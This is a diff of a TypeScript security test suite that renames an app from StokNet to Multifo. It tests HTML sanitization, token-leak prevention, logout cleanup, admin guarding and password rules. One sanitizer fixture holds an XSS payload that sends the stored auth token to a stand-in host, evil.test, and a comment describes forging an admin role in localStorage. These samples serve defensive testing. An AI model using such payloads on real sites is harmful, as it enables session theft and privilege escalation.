@@ -22,7 +22,7 @@ import { AuthService } from '../services/auth.service';
 import { SocialAuthService } from '../services/social-auth.service';
 import { adminGuard } from '../guards/admin.guard';
 
-describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
+describe('Multifo Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
     beforeEach(() => {
         localStorage.clear();
     });
@@ -40,15 +40,15 @@ describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
     it('sanitizeHtmlFragment strips scripts, iframes, event handlers, and javascript: URIs while preserving email layout', () => {
         const dirty = `
             <p style="color:#333">Merhaba</p>
-            <script>fetch('https://evil.test?t=' + localStorage.stoknet_token)</script>
+            <script>fetch('https://evil.test?t=' + localStorage.multifo_token)</script>
             <iframe src="https://evil.test"></iframe>
             <img src="logo.png" onerror="alert(1)" />
             <a href="javascript:alert(2)">Tıkla</a>
-            <a href="https://stoknet.example.com">Güvenli Link</a>
+            <a href="https://multifo.example.com">Güvenli Link</a>
         `;
         const clean = sanitizeHtmlFragment(dirty);
         expect(clean).toContain('<p style="color:#333">Merhaba</p>');
-        expect(clean).toContain('https://stoknet.example.com');
+        expect(clean).toContain('https://multifo.example.com');
         expect(clean.toLowerCase()).not.toContain('<script');
         expect(clean.toLowerCase()).not.toContain('<iframe');
         expect(clean.toLowerCase()).not.toContain('onerror');
@@ -85,8 +85,8 @@ describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
 
     it('isSameApiOrigin and authInterceptor block Bearer token leakage to third-party origins', async () => {
         expect(isSameApiOrigin('/api/products', '')).toBe(true);
-        expect(isSameApiOrigin('https://api.stoknet.com/api/orders', 'https://api.stoknet.com')).toBe(true);
-        expect(isSameApiOrigin('https://thirdparty.example.com/webhook', 'https://api.stoknet.com')).toBe(false);
+        expect(isSameApiOrigin('https://api.multifo.com.tr/api/orders', 'https://api.multifo.com.tr')).toBe(true);
+        expect(isSameApiOrigin('https://thirdparty.example.com/webhook', 'https://api.multifo.com.tr')).toBe(false);
         expect(isSameApiOrigin('https://thirdparty.example.com/webhook', '')).toBe(false);
         expect(isSameApiOrigin('//evil.example.com/api', '')).toBe(false);
 
@@ -117,14 +117,14 @@ describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
     });
 
     it('Backup filter and logout cleanup prevent credential and cross-tenant localStorage leakage', () => {
-        expect(isSafeBackupKey('stoknet_waybills_v1')).toBe(true);
-        expect(isSafeBackupKey('stoknet_token')).toBe(false);
-        expect(isSafeBackupKey('stoknet_refresh_token')).toBe(false);
-        expect(isSafeBackupKey('stoknet_user')).toBe(false);
-        expect(isSafeBackupKey('stoknet_oauth_state')).toBe(false);
+        expect(isSafeBackupKey('multifo_waybills_v1')).toBe(true);
+        expect(isSafeBackupKey('multifo_token')).toBe(false);
+        expect(isSafeBackupKey('multifo_refresh_token')).toBe(false);
+        expect(isSafeBackupKey('multifo_user')).toBe(false);
+        expect(isSafeBackupKey('multifo_oauth_state')).toBe(false);
 
-        expect(isSensitiveTenantStorageKey('stoknet_waybills_v1')).toBe(true);
-        expect(isSensitiveTenantStorageKey('stoknet_theme')).toBe(false);
+        expect(isSensitiveTenantStorageKey('multifo_waybills_v1')).toBe(true);
+        expect(isSensitiveTenantStorageKey('multifo_theme')).toBe(false);
 
         TestBed.configureTestingModule({
             providers: [
@@ -135,21 +135,21 @@ describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
         });
         const auth = TestBed.inject(AuthService);
 
-        localStorage.setItem('stoknet_theme', 'dark');
-        localStorage.setItem('stoknet_token', 'jwt-123');
-        localStorage.setItem('stoknet_refresh_token', 'ref-123');
-        localStorage.setItem('stoknet_user', JSON.stringify({ userName: 'ali', role: 'User' }));
-        localStorage.setItem('stoknet_waybills_v1', JSON.stringify([{ id: 'wb-1' }]));
-        localStorage.setItem('stoknet_credit_risk_v1', JSON.stringify([{ id: 'cr-1' }]));
+        localStorage.setItem('multifo_theme', 'dark');
+        localStorage.setItem('multifo_token', 'jwt-123');
+        localStorage.setItem('multifo_refresh_token', 'ref-123');
+        localStorage.setItem('multifo_user', JSON.stringify({ userName: 'ali', role: 'User' }));
+        localStorage.setItem('multifo_waybills_v1', JSON.stringify([{ id: 'wb-1' }]));
+        localStorage.setItem('multifo_credit_risk_v1', JSON.stringify([{ id: 'cr-1' }]));
 
         auth.clearAuth();
 
-        expect(localStorage.getItem('stoknet_token')).toBeNull();
-        expect(localStorage.getItem('stoknet_refresh_token')).toBeNull();
-        expect(localStorage.getItem('stoknet_user')).toBeNull();
-        expect(localStorage.getItem('stoknet_waybills_v1')).toBeNull();
-        expect(localStorage.getItem('stoknet_credit_risk_v1')).toBeNull();
-        expect(localStorage.getItem('stoknet_theme')).toBe('dark');
+        expect(localStorage.getItem('multifo_token')).toBeNull();
+        expect(localStorage.getItem('multifo_refresh_token')).toBeNull();
+        expect(localStorage.getItem('multifo_user')).toBeNull();
+        expect(localStorage.getItem('multifo_waybills_v1')).toBeNull();
+        expect(localStorage.getItem('multifo_credit_risk_v1')).toBeNull();
+        expect(localStorage.getItem('multifo_theme')).toBe('dark');
     });
 
     it('adminGuard rejects expired sessions and non-admin users', () => {
@@ -192,9 +192,9 @@ describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
 
         expect(extractJwtRole(jwt)).toBe('User');
 
-        // Saldırgan localStorage['stoknet_user'] içindeki rolü SuperAdmin olarak değiştiriyor
-        localStorage.setItem('stoknet_token', jwt);
-        localStorage.setItem('stoknet_user', JSON.stringify({
+        // Saldırgan localStorage['multifo_user'] içindeki rolü SuperAdmin olarak değiştiriyor
+        localStorage.setItem('multifo_token', jwt);
+        localStorage.setItem('multifo_user', JSON.stringify({
             userName: 'attacker',
             role: 'SuperAdmin',
             isPlatformAdmin: true,
@@ -245,6 +245,6 @@ describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
         expect(isStrongPassword('ALLUPPERCASE1')).toBe(false);
         expect(isStrongPassword('NoDigitsHere')).toBe(false);
         expect(isStrongPassword('Short1A')).toBe(false);
-        expect(isStrongPassword('StokNet2026!')).toBe(true);
+        expect(isStrongPassword('Multifo2026!')).toBe(true);
     });
 });
